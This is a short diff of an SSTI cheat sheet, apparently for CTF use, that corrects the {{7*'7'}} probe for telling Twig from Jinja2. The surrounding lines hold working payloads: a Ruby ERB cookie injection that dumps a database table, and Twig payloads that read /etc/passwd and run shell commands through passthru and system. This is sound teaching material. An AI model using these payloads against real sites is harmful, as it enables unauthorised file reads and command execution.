@@ -122,7 +122,7 @@ curl --cookie 'name=<%= Sequel::DATABASES.first[:players].all %>' ...
 ```twig
 {# Detection #}
 {{7*7}}   {# Returns 49 #}
-{{7*'7'}} {# Returns 7777777 (string repeat = Twig, not Jinja2) #}
+{{7*'7'}} {# Returns 49 (PHP numeric string); Jinja2 returns 7777777 for the same probe #}
 
 {# File read #}
 {{'/etc/passwd'|file_excerpt(1,30)}}
@@ -135,7 +135,7 @@ curl --cookie 'name=<%= Sequel::DATABASES.first[:players].all %>' ...
 {{['cat /flag.txt']|map('passthru')|join}}
 ```
 
-**Key insight:** Distinguish Twig from Jinja2 via `{{7*'7'}}` — Twig repeats the string (`7777777`), Jinja2 returns `49`. Twig 3.x removed `_self.env` access; use `|map('system')` filter chain instead.
+**Key insight:** Distinguish Twig from Jinja2 via `{{7*'7'}}` — Twig returns `49`, Jinja2 repeats the string (`7777777`). Twig 3.x removed `_self.env` access; use `|map('system')` filter chain instead.
 
 ### Vue.js Template Injection via toString.constructor (VolgaCTF 2018)
 
